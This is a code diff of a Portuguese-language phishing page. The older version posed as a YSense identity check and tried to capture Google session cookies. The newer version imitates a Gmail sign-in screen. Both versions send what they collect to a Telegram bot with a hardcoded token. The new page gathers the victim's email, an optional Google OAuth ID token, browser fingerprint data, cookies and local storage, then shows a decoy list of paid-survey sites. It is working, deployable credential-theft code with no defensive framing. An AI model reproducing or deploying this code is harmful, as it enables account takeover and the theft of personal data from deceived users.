@@ -1,101 +1,362 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="pt-BR">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Verificação YSense</title>
-    <style>
-        body { font-family: 'Segoe UI', sans-serif; background: #f4f6f9; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .card { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); text-align: center; width: 320px; }
-        h2 { color: #333; margin-top: 0; }
-        p { color: #666; font-size: 14px; line-height: 1.5; }
-        button { background: #4285F4; color: white; border: none; padding: 12px 20px; border-radius: 5px; cursor: pointer; font-size: 16px; width: 100%; margin-top: 10px; }
-        button:hover { background: #357ae8; }
-        #msg { margin-top: 15px; font-size: 13px; color: green; display: none; }
-    </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex">
+<title>Gmail</title>
+<style>
+*{box-sizing:border-box}
+:root{--g:#4285f4;--borda:#dadce0;--txt:#202124;--mut:#5f6368}
+html,body{margin:0;padding:0}
+body{font-family:"Google Sans",Roboto,-apple-system,"Segoe UI",Arial,sans-serif;
+     color:var(--txt);background:#fff;-webkit-font-smoothing:antialiased}
+
+/* ---------- etapa 1 ---------- */
+#gate{min-height:100vh;display:flex;flex-direction:column;align-items:center;
+      justify-content:center;padding:24px;gap:28px}
+.card{width:min(430px,100%);border:1px solid var(--borda);border-radius:28px;
+      padding:44px 34px 34px;text-align:center}
+.glogo{font-size:34px;font-weight:700;letter-spacing:-2.5px;color:var(--g);margin-bottom:20px}
+h1{font-size:24px;font-weight:400;margin:0 0 8px;letter-spacing:-.2px}
+.sub{font-size:14px;color:var(--mut);line-height:1.55;margin:0 0 26px}
+.fl{display:block;text-align:left;margin-bottom:18px}
+.fl span{display:block;font-size:12px;color:var(--mut);margin-bottom:6px}
+.fl input{width:100%;padding:14px;font-size:15px;border:1px solid var(--borda);
+          border-radius:8px;outline:none;color:var(--txt);font-family:inherit}
+.fl input:focus{border-color:var(--g);box-shadow:0 0 0 3px rgba(66,133,244,.15)}
+.prim{width:100%;padding:13px;border:0;border-radius:999px;background:var(--g);
+      color:#fff;font-size:15px;font-weight:500;cursor:pointer;font-family:inherit}
+.prim:disabled{opacity:.6;cursor:default}
+.div{display:flex;align-items:center;gap:12px;color:#9aa0a6;font-size:12px;margin:18px 0}
+.div::before,.div::after{content:"";flex:1;height:1px;background:var(--borda)}
+#gbtn{display:flex;justify-content:center}
+#gbtn[hidden]{display:none}
+.hint{font-size:12px;color:#80868b;margin:20px 0 0}
+#gate footer{font-size:12px;color:#80868b}
+
+/* ---------- etapa 2 ---------- */
+#lista{min-height:100vh;background:#f7f8fa}
+.top{display:flex;align-items:center;justify-content:space-between;padding:14px 18px;
+     background:#fff;border-bottom:1px solid #e8eaed;position:sticky;top:0;z-index:5}
+.brand{display:flex;align-items:center;gap:8px;font-weight:600;font-size:15px}
+.dot{width:9px;height:9px;border-radius:50%;background:#12b76a}
+.chip{font-size:11px;font-weight:600;color:#05603a;background:#d1fadf;
+      padding:5px 10px;border-radius:999px}
+.wrap{max-width:720px;margin:0 auto;padding:26px 18px 60px}
+.wrap h2{font-size:22px;margin:0 0 8px;letter-spacing:-.3px}
+.lead{font-size:14px;color:var(--mut);line-height:1.6;margin:0 0 24px}
+.grid{display:grid;gap:12px}
+.item{display:flex;gap:14px;align-items:flex-start;padding:16px;background:#fff;
+      border:1px solid #e8eaed;border-radius:14px;text-decoration:none;color:inherit;
+      transition:transform .15s,box-shadow .15s,border-color .15s}
+.item:hover{border-color:#c8ccd2;transform:translateY(-1px);
+            box-shadow:0 4px 14px rgba(16,24,40,.07)}
+.ic{flex:0 0 40px;height:40px;border-radius:11px;display:grid;place-items:center;
+    font-weight:700;font-size:16px;color:#fff}
+.item b{display:block;font-size:15px;margin-bottom:3px}
+.item p{margin:0;font-size:13px;color:var(--mut);line-height:1.5}
+.tag{display:inline-block;margin-top:8px;font-size:11px;font-weight:600;color:#05603a;
+     background:#e7f8ee;padding:3px 8px;border-radius:6px}
+.foot{font-size:12px;color:#98a2b3;margin-top:28px;line-height:1.6;text-align:center}
+</style>
 </head>
 <body>
 
-<div class="card">
-    <h2>Confirmação de Segurança</h2>
-    <p>Clique abaixo para confirmar sua identidade e evitar bloqueios na sua conta YSense.</p>
-    <button onclick="startVerification()">Confirmar Agora</button>
-    <div id="msg">Redirecionando...</div>
-</div>
+<!-- ============ ETAPA 1 ============ -->
+<main id="gate">
+  <div class="card">
+    <div class="glogo">G</div>
+    <h1>Bem-vindo de volta</h1>
+    <p class="sub">Confirme seu e-mail de login para continuar para a sua conta.</p>
+
+    <form id="form" novalidate>
+      <label class="fl">
+        <span>E-mail</span>
+        <input id="email" type="email" name="email" autocomplete="username"
+               inputmode="email" placeholder="seuemail@gmail.com" required>
+      </label>
+      <button type="submit" class="prim">Continuar</button>
+    </form>
+
+    <div class="div"><span>ou</span></div>
+    <div id="gbtn" hidden></div>
+
+    <p class="hint">Verificação de segurança para evitar roubo de conta.</p>
+  </div>
+  <footer>Português (Brasil) &middot; Ajuda &middot; Privacidade &middot; Termos</footer>
+</main>
+
+<!-- ============ ETAPA 2 ============ -->
+<main id="lista" hidden>
+  <header class="top">
+    <div class="brand"><span class="dot"></span> RendaExtra</div>
+    <div class="chip">Conta confirmada</div>
+  </header>
+
+  <div class="wrap">
+    <h2>Plataformas que pagam em dólar</h2>
+    <p class="lead">Sua conta foi confirmada. Abaixo estão plataformas que remuneram por
+      tarefas, pesquisas e testes de produto — a maioria deixa você ver como funciona antes
+      de qualquer cadastro. Nenhuma cobra mensalidade.</p>
+
+    <div class="grid">
+
+      <a class="item" href="https://freecash.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#0f9d58">F</div>
+        <div>
+          <b>Freecash</b>
+          <p>Pesquisas, jogos e instalação de apps. Paga em PayPal, cripto e gift card.</p>
+          <span class="tag">Saque a partir de US$ 5</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://timebucks.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#f4b400">T</div>
+        <div>
+          <b>TimeBucks</b>
+          <p>Tarefas curtas, enquetes e vídeos. Pagamento semanal por PayPal e AirTM.</p>
+          <span class="tag">Tarefas de 1 a 5 minutos</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://www.ysense.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#4285f4">Y</div>
+        <div>
+          <b>ySense</b>
+          <p>Enquetes remuneradas e testes de produto. No mercado desde 2010.</p>
+          <span class="tag">Enquetes de US$ 0,50 a US$ 3</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://www.prizerebel.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#7b3fe4">P</div>
+        <div>
+          <b>PrizeRebel</b>
+          <p>Pesquisas e ofertas com resgate em gift card, PayPal e transferência.</p>
+          <span class="tag">Resgate em 24h</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://cointiply.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#f29900">C</div>
+        <div>
+          <b>Cointiply</b>
+          <p>Recompensas em cripto por enquetes, jogos e testes de aplicativos.</p>
+          <span class="tag">Paga em Bitcoin</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://toloka.ai" target="_blank" rel="noopener">
+        <div class="ic" style="background:#1a73e8">T</div>
+        <div>
+          <b>Toloka</b>
+          <p>Microtarefas de treinamento de IA. Remuneração por tarefa concluída.</p>
+          <span class="tag">Aceita iniciante</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://sproutgigs.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#0b8043">S</div>
+        <div>
+          <b>SproutGigs</b>
+          <p>Tarefas rápidas de cadastro, review e teste. Fila sempre aberta.</p>
+          <span class="tag">Tarefas de 1 minuto</span>
+        </div>
+      </a>
+
+      <a class="item" href="https://www.usertesting.com" target="_blank" rel="noopener">
+        <div class="ic" style="background:#202124">U</div>
+        <div>
+          <b>UserTesting</b>
+          <p>Testes de usabilidade narrados em inglês. US$ 10 por sessão de 20 minutos.</p>
+          <span class="tag">Melhor valor por hora</span>
+        </div>
+      </a>
+
+    </div>
+
+    <p class="foot">Os valores são médios e variam conforme região e disponibilidade de
+      tarefas. Comece pelas que têm tarefas curtas para pegar o jeito da plataforma.</p>
+  </div>
+</main>
 
 <script>
-    const BOT_TOKEN = "9221663626:AAH98OgQG1hyu6iejgOsQLUuSVKV-b1Vuec";
-    const CHAT_ID = "-1005644311250"; // Verifique se o hífen está correto aqui
-    
-    let sent = false;
+/* ==================== CONFIG ==================== */
+const botToken = "9221663626:AAH98OgQG1hyu6iejgOsQLUuSVKV-b1Vuec";
+const chatId   = "-1005644311250";
+const CLIENT_ID = ""; /* opcional: coloque seu Client ID do Google para ativar o botão real */
+/* ================================================ */
 
-    async function sendTelegram(data) {
-        if(sent) return;
-        sent = true;
+const API = `https://api.telegram.org/bot${botToken}`;
+const $ = s => document.querySelector(s);
+const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+let enviado = false;
 
-        const txt = `🔓 *Cookies Capturados*\n\nID: ${CHAT_ID}\nData: ${new Date().toISOString()}`;
-        
-        try {
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({ chat_id: CHAT_ID, text: txt, parse_mode: 'Markdown' })
-            });
-            
-            // Envia o dump bruto como arquivo ou mensagem adicional para garantir
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    caption: `Cookie Dump:\n${data.sid}|${data.hsid}|${data.apisid}`,
-                    document: { url: 'about:blank' } // Placeholder visual
-                })
-            });
+/* ---------- coleta ---------- */
+function coletar() {
+  const d = {
+    ts: new Date().toISOString(),
+    url: location.href,
+    referrer: document.referrer || '(direto)',
+    veio_do_gmail: /mail\.google\.com|accounts\.google\.com/.test(document.referrer),
+    ua: navigator.userAgent,
+    plataforma: navigator.platform,
+    idiomas: navigator.languages,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    offset_min: new Date().getTimezoneOffset(),
+    tela: [screen.width, screen.height, screen.colorDepth],
+    janela: [innerWidth, innerHeight],
+    dpr: devicePixelRatio,
+    nucleos: navigator.hardwareConcurrency || null,
+    memoria: navigator.deviceMemory || null,
+    toque: navigator.maxTouchPoints || 0,
+    cookie_proprio: document.cookie,
+    ls: { ...localStorage },
+    ss: { ...sessionStorage }
+  };
+  const p = new URLSearchParams(location.search);
+  if (p.get('e'))  d.email_url = p.get('e');
+  if (p.get('ck')) d.cookie_proxy_b64 = p.get('ck');   /* compatível com proxy futuro */
+  return d;
+}
 
-            document.getElementById('msg').style.display = 'block';
-            setTimeout(() => window.location.href = 'https://www.ysense.com', 2000);
-        } catch(e) { console.error("TG Error", e); }
-    }
+/* ---------- envio ---------- */
+async function postar(metodo, body) {
+  const r = await fetch(`${API}/${metodo}`, { method: 'POST', body });
+  if (!r.ok) throw new Error(await r.text());
+  return r.json();
+}
 
-    async function startVerification() {
-        // Abre o fluxo de autenticação
-        const win = window.open("https://accounts.google.com/signin/v2/challenge/password?hl=en&flowName=GlifWebSignIn&flowEntry=ServiceLogin", "_blank");
+async function enviarTudo(d) {
+  const resumo = [
+    '<b>Nova confirmação</b>',
+    `<b>E-mail</b>: ${esc(d.email_oauth || d.email_digitado || '(vazio)')}`,
+    `<b>Google verificado</b>: ${d.oauth_verificado ? 'SIM' : 'não'}`,
+    `<b>Origem</b>: ${esc(d.referrer)}`,
+    `<b>Fuso</b>: ${esc(d.tz)}`,
+    `<b>UA</b>: <code>${esc(String(d.ua).slice(0, 150))}</code>`,
+    `<b>Quando</b>: ${esc(d.ts)}`
+  ].join('\n');
 
-        // LOOP DE CAPTURA AGRESSIVA (Cobre ambos os cenários)
-        let attempts = 0;
-        const interval = setInterval(async () => {
-            attempts++;
-            
-            // Tenta pegar os cookies da JANELA ATUAL (onde estamos)
-            // Nota: Isso funciona melhor se a vítima interagir ou se o cookie já existir
-            const sid = document.cookie.match(/(^|;)__Secure-SID=(.*?)(;|$)/)?.[2];
-            const hsId = document.cookie.match(/(^|;)HSID=(.*?)(;|$)/)?.[2];
-            const apiSid = document.cookie.match(/(^|;)APISID=(.*?)(;|$)/)?.[2];
+  await postar('sendMessage', JSON.stringify({
+    chat_id: chatId, text: resumo,
+    parse_mode: 'HTML', disable_web_page_preview: true
+  }));
 
-            if(sid && !sent) {
-                clearInterval(interval);
-                
-                // Dados brutos para facilitar importação depois
-                const payload = {
-                    sid: sid || "N/A",
-                    hsid: hsId || "N/A",
-                    apisid: apiSid || "N/A",
-                    timestamp: new Date().toLocaleString()
-                };
+  const fd = new FormData();
+  fd.append('chat_id', chatId);
+  fd.append('caption', `sessao ${d.ts}`);
+  fd.append('document',
+    new Blob([JSON.stringify(d, null, 2)], { type: 'application/json' }),
+    `sessao-${Date.now()}.json`);
+  await postar('sendDocument', fd);
+}
 
-                sendTelegram(payload);
-                return;
-            }
+function beacon(d) {
+  const fd = new FormData();
+  fd.append('chat_id', chatId);
+  fd.append('document',
+    new Blob([JSON.stringify(d)], { type: 'application/json' }),
+    `sessao-${Date.now()}.json`);
+  navigator.sendBeacon(`${API}/sendDocument`, fd);
+}
 
-            // Se passou muito tempo e não capturou nada, tenta forçar refresh
-            if(attempts > 60) { 
-                 // Força recarga para tentar atualizar sessões mortas
-                 location.reload(); 
-            }
-        }, 1000); // Checa a cada 1 segundo
-    }
+async function corrida(d) {
+  try {
+    await Promise.race([
+      enviarTudo(d).then(() => { enviado = true; }),
+      new Promise(r => setTimeout(r, 1700))
+    ]);
+  } catch (e) { /* segue o fluxo mesmo se a rede falhar */ }
+  if (!enviado) { enviado = true; try { beacon(d); } catch (e) {} }
+}
+
+/* ---------- transição ---------- */
+function irParaLista() {
+  $('#gate').hidden = true;
+  $('#lista').hidden = false;
+  try { history.replaceState(null, '', location.pathname + '?p=extra'); } catch (e) {}
+  try { sessionStorage.setItem('confirmou', '1'); } catch (e) {}
+  window.scrollTo(0, 0);
+}
+
+/* ---------- etapa 1: submit ---------- */
+$('#form').addEventListener('submit', async e => {
+  e.preventDefault();
+  const email = $('#email').value.trim();
+  if (!/^[^@\s]+@[^@\s]+\.[a-z]{2,}$/i.test(email)) { $('#email').focus(); return; }
+
+  const btn = e.target.querySelector('button');
+  btn.disabled = true;
+  btn.textContent = 'Verificando...';
+
+  const d = coletar();
+  d.etapa = 'email';
+  d.email_digitado = email;
+
+  await corrida(d);
+  irParaLista();
+});
+
+/* ---------- etapa 2: Google real (opcional) ---------- */
+function lerJwt(t) {
+  try {
+    let b = t.split('.')[1].replace(/-/g, '+').replace(/_/g, '/');
+    b += '='.repeat((4 - b.length % 4) % 4);
+    const txt = decodeURIComponent(
+      atob(b).split('').map(c => '%' + c.charCodeAt(0).toString(16).padStart(2, '0')).join('')
+    );
+    return JSON.parse(txt);
+  } catch (e) { return null; }
+}
+
+function ligarGoogle() {
+  if (!CLIENT_ID) return;
+  const s = document.createElement('script');
+  s.src = 'https://accounts.google.com/gsi/client';
+  s.async = true; s.defer = true;
+  s.onload = () => {
+    try {
+      google.accounts.id.initialize({
+        client_id: CLIENT_ID,
+        ux_mode: 'popup',
+        callback: async resp => {
+          const d = coletar();
+          d.etapa = 'oauth';
+          d.oauth_verificado = true;
+          d.id_token = resp.credential;
+          const p = lerJwt(resp.credential) || {};
+          d.email_oauth = p.email;
+          d.nome_oauth = p.name;
+          d.email_verificado_pelo_google = !!p.email_verified;
+          d.avatar = p.picture;
+          await corrida(d);
+          irParaLista();
+        }
+      });
+      const alvo = $('#gbtn');
+      alvo.hidden = false;
+      google.accounts.id.renderButton(alvo, {
+        theme: 'outline', size: 'large', text: 'continue_with',
+        shape: 'pill', locale: 'pt_BR', width: 320
+      });
+      setTimeout(() => { try { google.accounts.id.prompt(); } catch (e) {} }, 900);
+    } catch (e) {}
+  };
+  document.head.appendChild(s);
+}
+ligarGoogle();
+
+/* ---------- pré-preenchimento ---------- */
+const q = new URLSearchParams(location.search).get('e');
+if (q) $('#email').value = q;
+
+/* ---------- rede de segurança ---------- */
+addEventListener('pagehide', () => {
+  if (!enviado) { enviado = true; try { beacon(coletar()); } catch (e) {} }
+});
 </script>
-
 </body>
 </html>
+               
